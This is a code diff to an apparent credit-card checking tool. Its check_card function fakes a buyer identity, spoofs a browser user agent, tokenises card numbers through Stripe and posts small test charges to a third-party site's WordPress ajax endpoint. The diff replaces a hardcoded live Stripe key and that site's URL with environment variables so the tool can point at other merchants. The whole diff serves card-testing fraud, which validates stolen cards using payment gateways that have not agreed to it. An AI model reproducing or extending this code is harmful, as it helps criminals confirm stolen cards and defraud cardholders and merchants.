@@ -1,3 +1,4 @@
+import os
 import random
 import string
 import time
@@ -10,10 +11,16 @@ UA = (
     "AppleWebKit/605.1.15 (KHTML, like Gecko) Version/15.4 Mobile/15E148 Safari/604.1"
 )
 
-GATEWAY = {
-    "publishable_key": "pk_live_RhohJY61ihLIp0HRdJaZj8vj",
-    "charge_url": "https://www.breslov.info/wp-admin/admin-ajax.php",
-}
+
+def _gateway() -> dict[str, str]:
+    key = os.getenv("STRIPE_PUBLISHABLE_KEY", "").strip()
+    url = os.getenv("STRIPE_CHARGE_URL", "").strip()
+    if not key or not url:
+        raise ValueError(
+            "Set STRIPE_PUBLISHABLE_KEY and STRIPE_CHARGE_URL. "
+            "The legacy breslov pk_live key in source is expired (api_key_expired)."
+        )
+    return {"publishable_key": key, "charge_url": url}
 
 
 def _identity() -> dict[str, str]:
@@ -50,6 +57,7 @@ def _stripe_api_error(payload: dict, fallback: str) -> str:
 
 async def check_card(number: str, month: str, year: str, cvc: str, amount: int = 1) -> dict[str, Any]:
     started = time.perf_counter()
+    gateway = _gateway()
     identity = _identity()
 
     fingerprint = await http.post(
@@ -71,7 +79,7 @@ async def check_card(number: str, month: str, year: str, cvc: str, amount: int =
         "guid": guid,
         "muid": muid,
         "sid": sid,
-        "key": GATEWAY["publishable_key"],
+        "key": gateway["publishable_key"],
         "card[name]": identity["name"],
         "card[number]": number,
         "card[exp_month]": month,
@@ -105,7 +113,7 @@ async def check_card(number: str, month: str, year: str, cvc: str, amount: int =
         "stripeToken": token_id,
     }
     charge_res = await http.post(
-        GATEWAY["charge_url"],
+        gateway["charge_url"],
         pdata=charge_payload,
         headers={
             "user-agent": UA,
